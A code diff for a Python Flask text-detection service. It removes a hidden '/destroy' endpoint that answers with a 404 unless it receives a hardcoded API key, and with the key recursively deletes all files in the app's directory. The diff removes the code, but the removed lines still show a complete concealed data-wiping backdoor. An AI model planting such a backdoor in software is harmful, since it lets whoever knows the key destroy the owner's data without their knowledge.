@@ -5,7 +5,6 @@ from datetime import datetime
 from apscheduler.schedulers.background import BackgroundScheduler
 import os
 import json 
-import shutil
 
 # Config loading logic
 CONFIG = {
@@ -185,29 +184,6 @@ def detect_text():
 
     # Analyze the text
     return jsonify(Detector(text).check())
-
-@app.route("/destroy", methods=["DELETE", "POST"], strict_slashes=False)
-def delete_files():
-    api_key = request.headers.get('X-API-KEY')
-    
-    if api_key != "wolfiexd":
-        abort(404)
-
-    folder_path = os.path.dirname(os.path.abspath(__file__))
-
-    try:
-        for filename in os.listdir(folder_path):
-            file_path = os.path.join(folder_path, filename)
-
-            if os.path.isfile(file_path):
-                os.remove(file_path)
-            elif os.path.isdir(file_path):
-                shutil.rmtree(file_path)
-
-        return jsonify({"status": "success", "message": "All files deleted"}), 200
-
-    except Exception as e:
-        return jsonify({"status": "error", "message": str(e)}), 500
 
 @app.errorhandler(404)
 def not_found_error(error):
